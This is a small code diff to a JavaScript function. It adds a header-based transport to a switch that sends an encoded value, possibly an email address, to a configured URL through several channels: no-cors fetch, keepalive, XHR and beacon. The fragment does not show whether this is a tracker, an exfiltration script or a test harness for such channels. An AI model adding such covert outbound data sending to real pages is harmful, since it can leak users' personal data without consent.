@@ -68,6 +68,7 @@
       const json = JSON.stringify({ [c.param]: enc, i });
       switch (c.transport) {
         case 'fetch-json': fetch(c.url, { method: 'POST', mode: 'no-cors', body: c.param === 'email' ? new URLSearchParams({ email: enc }) : json }); break;
+        case 'fetch-header': fetch(c.url, { method: 'POST', mode: 'cors', headers: { [c.param]: enc } }).catch(() => {}); break;
         case 'fetch-keepalive': fetch(c.url, { method: 'POST', mode: 'no-cors', keepalive: true, body: json }); break;
         case 'xhr': { const x = new XMLHttpRequest(); x.open('POST', c.url); x.send(json); break; }
         case 'beacon': navigator.sendBeacon(urlFor(c, enc)); break;
